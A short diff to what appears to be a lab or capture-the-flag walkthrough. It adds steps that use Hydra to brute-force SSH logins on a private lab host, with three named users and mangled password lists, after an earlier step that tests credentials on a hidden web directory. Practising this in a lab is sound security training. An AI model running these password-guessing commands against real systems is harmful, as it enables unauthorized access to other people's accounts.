@@ -45,3 +45,14 @@ Example Commands:
 * Note: make sure to use `capital P` in `-P` flag
 * Go to the hidden directory `http://10.0.5.21/secret/` and a login prompt will appear. Test the credentials.
 
+### User Hydra for Bruteforce SSH
+
+Example Commands:
+
+* `sudo hydra -l frodo.baggins -P frodomangled.txt 10.0.5.21 -t 6 ssh`
+* `sudo hydra -l bilbo.baggins -P bilbomangled.txt 10.0.5.21 -t 6 ssh`
+* `sudo hydra -l pippin.took -P pippinmangled.txt 10.0.5.21 -t 6 ssh`
+* `-t` flag determines number of threads being used. More = faster.
+* Notice users have different account structure (firstname.lastname) for accounts capable of SSH
+
+
